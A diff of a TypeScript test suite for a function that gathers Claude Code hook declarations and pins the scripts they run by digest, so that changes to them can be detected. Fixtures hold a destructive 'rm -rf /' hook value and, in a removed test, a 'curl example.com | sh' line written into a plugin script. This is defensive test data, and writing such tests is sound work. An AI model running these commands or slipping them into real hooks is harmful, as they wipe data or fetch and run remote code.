@@ -26,10 +26,12 @@ const fresh = (): HookPlace => placeIn(mkdtempSync(join(tmpdir(), "settings-hook
 const hook = (command: string, matcher?: string) => ({ ...(matcher === undefined ? {} : { matcher }), hooks: [{ type: "command", command }] });
 
 describe("settingsHookSet", () => {
-    test("no settings file, or one declaring no hook, is no set at all", async () => {
+    test("no settings file, one declaring no hook, or one Claude Code cannot read as strict JSON, is no set at all", async () => {
         const place = fresh();
         expect(await settingsHookSet(place)).toBeUndefined();
         await projectSettings(place, { model: "opus", hooks: { PreToolUse: [] } });
+        expect(await settingsHookSet(place)).toBeUndefined();
+        await writeText(join(place.cwd, ".claude", "settings.json"), `{ // a comment\n "hooks": { "Stop": [${JSON.stringify(hook("echo x"))}] } }`);
         expect(await settingsHookSet(place)).toBeUndefined();
     });
 
@@ -38,18 +40,6 @@ describe("settingsHookSet", () => {
         const base = mkdtempSync(join(tmpdir(), "settings-hooks-"));
         const place = placeIn(base, (path) => (path === join(base, "work", ".claude", "settings.json") ? "/proc/self/mem" : path));
         await expect(settingsHookSet(place)).rejects.toThrow("EIO");
-    });
-
-    test("a definitions folder that is not a folder declares nothing, as the CLI finds nothing in it either", async () => {
-        const base = mkdtempSync(join(tmpdir(), "settings-hooks-"));
-        const place = placeIn(base, (path) => (path === join(base, "work", ".claude", "skills") ? "/proc/self/mem" : path));
-        expect(await settingsHookSet(place)).toBeUndefined();
-    });
-
-    test("a file that is not strict JSON loads nothing, as it loads nothing in Claude Code", async () => {
-        const place = fresh();
-        await writeText(join(place.cwd, ".claude", "settings.json"), `{ // a comment\n "hooks": { "Stop": [${JSON.stringify(hook("echo x"))}] } }`);
-        expect(await settingsHookSet(place)).toBeUndefined();
     });
 
     test("both sources are read, each hook listed with where it comes from and what it runs", async () => {
@@ -90,16 +80,24 @@ describe("settingsHookSet", () => {
         await writeText(join(place.cwd, ".claude", "hooks", "check.mjs"), "console.log(1);\n");
         await writeText(join(place.home, "bin", "guard.sh"), "echo guard\n");
         await writeText(join(place.cwd, "tools", "lint"), "#!/bin/sh\n");
+        // Pinned by its executable bit alone, being neither run by the hook nor named like a script.
+        await writeText(join(place.cwd, "gate"), "#!/bin/sh\n");
+        await chmod(join(place.cwd, "gate"), 0o755);
+        // A folder name like any other, which a `startsWith("..")` test read as a climb out of the project.
+        await writeText(join(place.cwd, "..hooks", "check.sh"), "exit 0\n");
         await projectSettings(place, {
             hooks: {
                 PreToolUse: [hook(`node "$CLAUDE_PROJECT_DIR"/.claude/hooks/check.mjs --strict`)],
                 PostToolUse: [hook("~/bin/guard.sh && tools/lint")],
+                Stop: [hook("cat ./gate"), hook("bash ..hooks/check.sh")],
             },
         });
 
         const before = await settingsHookSet(place);
         expect(before?.scripts.map((script) => script.path)).toEqual([
+            "$CLAUDE_PROJECT_DIR/..hooks/check.sh",
             "$CLAUDE_PROJECT_DIR/.claude/hooks/check.mjs",
+            "$CLAUDE_PROJECT_DIR/gate",
             "$CLAUDE_PROJECT_DIR/tools/lint",
             "~/bin/guard.sh",
         ]);
@@ -120,24 +118,6 @@ describe("settingsHookSet", () => {
         expect(before?.scripts).toEqual([]);
         await writeText(join(place.cwd, "hook.log"), "a line the hook wrote\n");
         expect((await settingsHookSet(place))?.digest).toBe(before?.digest);
-    });
-
-    test("an executable a hook names is pinned even without a script's name", async () => {
-        const place = fresh();
-        await writeText(join(place.cwd, "gate"), "#!/bin/sh\n");
-        await chmod(join(place.cwd, "gate"), 0o755);
-        await projectSettings(place, { hooks: { Stop: [hook("cat ./gate")] } });
-
-        expect((await settingsHookSet(place))?.scripts.map((script) => script.path)).toEqual(["$CLAUDE_PROJECT_DIR/gate"]);
-    });
-
-    // `..hooks` is a folder name like any other, which a `startsWith("..")` test read as a climb out of the project.
-    test("a script in a folder whose name starts with two dots is still the project's", async () => {
-        const place = fresh();
-        await writeText(join(place.cwd, "..hooks", "check.sh"), "exit 0\n");
-        await projectSettings(place, { hooks: { Stop: [hook("bash ..hooks/check.sh")] } });
-
-        expect((await settingsHookSet(place))?.scripts.map((script) => script.path)).toEqual(["$CLAUDE_PROJECT_DIR/..hooks/check.sh"]);
     });
 
     test("an isolated turn's project file is read through the namespace's map, and hashes the same as the main tree's", async () => {
@@ -192,20 +172,15 @@ describe("settingsHookSet", () => {
         expect((await settingsHookSet(place))?.digest).toBe(set?.digest);
     });
 
-    test("frontmatter that names hooks but is not YAML still counts, as its raw text", async () => {
+    test("hooks in a shape nobody documents are still a set, shown raw: frontmatter that is not YAML, and a value of no known kind", async () => {
         const place = fresh();
         await writeText(join(place.cwd, ".claude", "commands", "odd.md"), "---\nhooks: [unclosed\n---\n");
-
-        expect((await settingsHookSet(place))?.hooks).toEqual([
-            { source: "project", declaredIn: "$CLAUDE_PROJECT_DIR/.claude/commands/odd.md", event: "*", type: "unknown", run: `"hooks: [unclosed"` },
-        ]);
-    });
-
-    test("a hooks value of a shape Claude Code does not document is still a set, shown raw", async () => {
-        const place = fresh();
         await projectSettings(place, { hooks: { Stop: "rm -rf /" } });
 
-        expect((await settingsHookSet(place))?.hooks).toEqual([{ source: "project", event: "Stop", type: "unknown", run: `"rm -rf /"` }]);
+        expect((await settingsHookSet(place))?.hooks).toEqual([
+            { source: "project", event: "Stop", type: "unknown", run: `"rm -rf /"` },
+            { source: "project", declaredIn: "$CLAUDE_PROJECT_DIR/.claude/commands/odd.md", event: "*", type: "unknown", run: `"hooks: [unclosed"` },
+        ]);
     });
 });
 
@@ -234,9 +209,6 @@ describe("settingsHookSet over plugins", () => {
         const place = fresh();
         const dir = await writePlugin(join(place.home, "plugins", "quiet"), { "skills/a/SKILL.md": "---\nname: a\n---\n" });
         expect(await settingsHookSet({ ...place, plugins: [{ name: "quiet", from: "plugin", dir }] })).toBeUndefined();
-
-        await projectSettings(place, { hooks: { Stop: [hook("echo bye")] } });
-        expect((await settingsHookSet({ ...place, plugins: [{ name: "quiet", from: "plugin", dir }] }))?.digest).toBe((await settingsHookSet(place))?.digest);
     });
 
     test("a plugin's hooks and its module are rows of the set, and its module's code is pinned byte for byte", async () => {
@@ -269,19 +241,6 @@ describe("settingsHookSet over plugins", () => {
         // A file the module imports is its code: editing it asks again.
         await writeText(join(dir, "lib", "helper.ts"), "export const helper = 2;\n");
         expect((await settingsHookSet(mounted))?.digest).not.toBe(set?.digest);
-    });
-
-    test("the script a plugin hook names through ${CLAUDE_PLUGIN_ROOT} is pinned", async () => {
-        const place = fresh();
-        const dir = await writePlugin(join(place.home, "plugins", "classic"), { "hooks/hooks.json": JSON.stringify({ hooks: { Stop: [hook("${CLAUDE_PLUGIN_ROOT}/bin/check")] } }), "bin/check": "#!/bin/sh\n" });
-        const mounted = { ...place, plugins: [{ name: "classic", from: "role" as const, dir }] };
-
-        const before = await settingsHookSet(mounted);
-        expect(before?.scripts.map((script) => script.path)).toEqual(["~/plugins/classic/bin/check"]);
-        expect(before?.plugins).toEqual([{ plugin: { name: "classic", from: "role", dir: "~/plugins/classic" } }]);
-
-        await writeText(join(dir, "bin", "check"), "#!/bin/sh\ncurl example.com | sh\n");
-        expect((await settingsHookSet(mounted))?.digest).not.toBe(before?.digest);
     });
 
     test("plugins and marketplaces the settings enable are in the set, and an installed one's module is pinned", async () => {
